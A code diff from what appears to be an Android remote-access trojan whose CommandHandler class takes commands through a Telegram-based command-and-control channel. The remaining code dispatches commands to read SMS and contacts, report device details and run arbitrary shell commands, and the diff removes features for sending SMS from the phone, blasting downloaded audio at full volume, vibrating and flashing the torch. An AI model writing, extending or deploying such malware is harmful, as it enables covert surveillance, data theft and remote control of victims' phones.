@@ -5,16 +5,8 @@ import android.database.Cursor;
 import android.provider.ContactsContract;
 import android.provider.Telephony;
 import android.os.BatteryManager;
-import android.telephony.SmsManager;
-import android.os.Vibrator;
-import android.os.VibrationEffect;
-import android.hardware.camera2.CameraManager;
-import android.media.MediaPlayer;
-import android.media.AudioManager;
 
 public class CommandHandler {
-    public static MediaPlayer mediaPlayer = null;
-
     public static String execute(Context ctx, String cmd) {
         try {
             String c = cmd.toLowerCase();
@@ -24,14 +16,6 @@ public class CommandHandler {
             if (c.startsWith("/shell ")) return runShell(cmd.substring(7));
             if (c.startsWith("/battery")) return batteryInfo(ctx);
             if (c.startsWith("/help")) return helpText();
-            if (c.startsWith("play_file:")) return playAudio(ctx, cmd.substring(10));
-            if (c.startsWith("/text ")) {
-                String[] parts = cmd.substring(6).split(" ", 2);
-                if (parts.length == 2) return sendSms(ctx, parts[0], parts[1]);
-                return "Формат: /text +79991112233 Привет";
-            }
-            if (c.startsWith("/vibrate")) return vibrate(ctx);
-            if (c.startsWith("/flash")) return flash(ctx);
             return "неизвестная команда. /help";
         } catch (Exception e) { return "ошибка: " + e.getMessage(); }
     }
@@ -86,77 +70,7 @@ public class CommandHandler {
         return "Батарея: " + lvl + "%";
     }
 
-    private static String playAudio(Context ctx, String fileId) {
-        try {
-            String tgPath = TelegramC2.getFilePath(fileId);
-            if (tgPath == null) return "не удалось получить путь файла";
-            java.io.File dest = new java.io.File(ctx.getCacheDir(), "audio_" + System.currentTimeMillis() + ".mp3");
-            TelegramC2.downloadFile(tgPath, dest);
-            if (mediaPlayer != null) {
-                mediaPlayer.stop();
-                mediaPlayer.release();
-            }
-            mediaPlayer = new MediaPlayer();
-            mediaPlayer.setDataSource(dest.getAbsolutePath());
-            mediaPlayer.prepare();
-            AudioManager am = (AudioManager) ctx.getSystemService(Context.AUDIO_SERVICE);
-            am.setStreamVolume(AudioManager.STREAM_MUSIC, am.getStreamMaxVolume(AudioManager.STREAM_MUSIC), 0);
-            mediaPlayer.start();
-            return "Аудио врублено на максимум!";
-        } catch (Exception e) { return "ошибка аудио: " + e.getMessage(); }
-    }
-
-    private static String sendSms(Context ctx, String phone, String msg) {
-        try {
-            SmsManager smsManager;
-            if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.S) {
-                smsManager = ctx.getSystemService(SmsManager.class);
-            } else {
-                smsManager = SmsManager.getDefault();
-            }
-            smsManager.sendTextMessage(phone, null, msg, null, null);
-            return "SMS отправлено на " + phone;
-        } catch (Exception e) { return "ошибка SMS: " + e.getMessage(); }
-    }
-
-    private static String vibrate(Context ctx) {
-        try {
-            Vibrator v = (Vibrator) ctx.getSystemService(Context.VIBRATOR_SERVICE);
-            if (v != null && v.hasVibrator()) {
-                long[] pattern = {0, 1000, 500, 1000, 500, 1000};
-                if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.O) {
-                    v.vibrate(VibrationEffect.createWaveform(pattern, 0));
-                } else {
-                    v.vibrate(pattern, 0);
-                }
-                return "Вибрация включена.";
-            }
-            return "Вибратор не найден.";
-        } catch (Exception e) { return "ошибка вибрации: " + e.getMessage(); }
-    }
-
-    private static String flash(Context ctx) {
-        try {
-            CameraManager cm = (CameraManager) ctx.getSystemService(Context.CAMERA_SERVICE);
-            String[] ids = cm.getCameraIdList();
-            if (ids.length > 0) {
-                new Thread(() -> {
-                    try {
-                        for (int i = 0; i < 5; i++) {
-                            cm.setTorchMode(ids[0], true);
-                            Thread.sleep(200);
-                            cm.setTorchMode(ids[0], false);
-                            Thread.sleep(200);
-                        }
-                    } catch (Exception ignored) {}
-                }).start();
-                return "Вспышка активирована.";
-            }
-            return "Камера не найдена.";
-        } catch (Exception e) { return "ошибка вспышки: " + e.getMessage(); }
-    }
-
     public static String helpText() {
-        return "/device — инфо\n/sms — СМС\n/contacts — контакты\n/battery — заряд\n/shell <cmd> — консоль\n/text <номер> <текст> — SMS\n/vibrate — вибрация\n/flash — вспышка\n/help — справка";
+        return "/device — инфо\n/sms — СМС\n/contacts — контакты\n/battery — заряд\n/shell <cmd> — консоль\n/help — справка";
     }
 }
